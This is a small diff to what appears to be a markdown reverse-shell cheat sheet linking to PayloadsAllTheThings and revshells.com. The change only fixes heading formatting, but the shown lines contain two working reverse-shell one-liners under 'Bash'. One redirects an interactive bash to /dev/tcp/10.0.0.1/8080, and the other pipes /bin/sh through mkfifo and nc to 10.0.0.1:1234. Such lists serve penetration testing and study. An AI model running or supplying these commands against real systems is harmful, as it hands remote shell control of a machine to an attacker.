@@ -9,9 +9,9 @@ https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20an
 https://revshells.com
 
 ## Bash
-###Method 1
+### Method 1
      bash -i >& /dev/tcp/10.0.0.1/8080 0>&1
-###Method 2
+### Method 2
      rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.0.0.1 1234 >/tmp/f
 
 ## Perl
